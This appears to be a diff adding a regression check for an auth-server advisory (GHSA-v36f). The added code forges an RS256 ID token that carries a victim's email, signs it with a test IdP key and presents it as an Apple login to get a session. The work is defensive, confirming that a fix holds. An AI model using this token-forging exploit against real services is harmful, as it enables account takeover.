@@ -7,6 +7,10 @@ package regress
 
 import (
 	"context"
+	"crypto"
+	"crypto/rand"
+	"crypto/rsa"
+	"crypto/sha256"
 	"encoding/base64"
 	"encoding/json"
 	"fmt"
@@ -43,6 +47,14 @@ const (
 	attempts  = 20
 )
 
+// GHSA-v36f: the attacker's OIDC issuer (the fixtures) and the Apple client id
+// enabled in deploy/auth-v2.184.0.env and deploy/auth-v2.185.0.env.
+const (
+	v36fIssuer   = "https://idp.sello.test:59000"
+	v36fClientID = "sello.apple.client"
+	idpKID       = "sello-test-idp-oidc"
+)
+
 // Advisory is a known advisory with its vulnerable and fixed versions.
 type Advisory struct {
 	Vulnerable, Fixed string
@@ -54,6 +66,7 @@ var Advisories = map[string]Advisory{
 	"ghsa-3529":    {"v2.163.0", "v2.163.1", ghsa3529},
 	"ant-cgr7y3j8": {"v2.193.0", "v2.193.1", antCGR7Y3J8},
 	"ant-ct4zxp4z": {"v2.193.0", "v2.193.1", antCT4ZXP4Z},
+	"ghsa-v36f":    {"v2.184.0", "v2.185.0", ghsaV36f},
 }
 
 // Observe brings the bench up at version with refresh tokens v1 (the
@@ -297,6 +310,65 @@ func claimAAL(jwt string) string {
 	}
 	json.Unmarshal(payload, &claims)
 	return claims.AAL
+}
+
+// ghsaV36f creates a victim, then as the attacker presents to
+// POST /token?grant_type=id_token an ID token signed by the fixtures issuer
+// carrying the victim's email, with provider "apple" and aud the Apple client
+// id. Before the fix the Apple branch trusts the issuer from the request body
+// (internal/api/token_oidc.go of v2.184.0), so a session is issued; v2.185.0
+// detects the issuer from the token and rejects a non-Apple one.
+func ghsaV36f(ctx context.Context, rec *httprec.Recorder) (bool, string, error) {
+	admin, err := stack.AdminToken()
+	if err != nil {
+		return false, "", err
+	}
+	email := fmt.Sprintf("ghsa-v36f-victim-%d@regress.sello.test", time.Now().UnixNano())
+	if err := call(ctx, rec, victim, "/admin/users", admin, map[string]any{"email": email, "email_confirm": true}, nil); err != nil {
+		return false, "", err
+	}
+	key, err := stack.IDPOIDCKey()
+	if err != nil {
+		return false, "", err
+	}
+	idToken, err := signIDToken(key, v36fIssuer, v36fClientID, email)
+	if err != nil {
+		return false, "", err
+	}
+	body, _ := json.Marshal(map[string]any{"id_token": idToken, "provider": "apple", "issuer": v36fIssuer})
+	resp, err := rec.Do(ctx, attacker, http.MethodPost, authURL+"/token?grant_type=id_token", http.Header{"Content-Type": {"application/json"}}, body)
+	if err != nil {
+		return false, "", err
+	}
+	vulnerable := resp.Status == http.StatusOK && field(resp.Body, "access_token") != ""
+	return vulnerable, fmt.Sprintf("atacante POST /token?grant_type=id_token con emisor %s y aud %s: estado %d", v36fIssuer, v36fClientID, resp.Status), nil
+}
+
+// signIDToken signs an ID token with the fixtures OIDC key and kid, so it
+// verifies against the JWKS the fixtures publish at the issuer.
+func signIDToken(key *rsa.PrivateKey, issuer, aud, email string) (string, error) {
+	now := time.Now().Unix()
+	b64 := base64.RawURLEncoding.EncodeToString
+	header, _ := json.Marshal(map[string]string{"alg": "RS256", "typ": "JWT", "kid": idpKID})
+	claims, _ := json.Marshal(map[string]any{
+		"iss": issuer, "aud": aud, "sub": "ghsa-v36f-attacker",
+		"email": email, "email_verified": true, "iat": now, "exp": now + 3600,
+	})
+	signing := b64(header) + "." + b64(claims)
+	sum := sha256.Sum256([]byte(signing))
+	sig, err := rsa.SignPKCS1v15(rand.Reader, key, crypto.SHA256, sum[:])
+	if err != nil {
+		return "", err
+	}
+	return signing + "." + b64(sig), nil
+}
+
+// field is a top-level string field of a JSON body, or "".
+func field(body []byte, name string) string {
+	var v map[string]any
+	json.Unmarshal(body, &v)
+	s, _ := v[name].(string)
+	return s
 }
 
 // login creates a confirmed user through the admin API and logs it in with
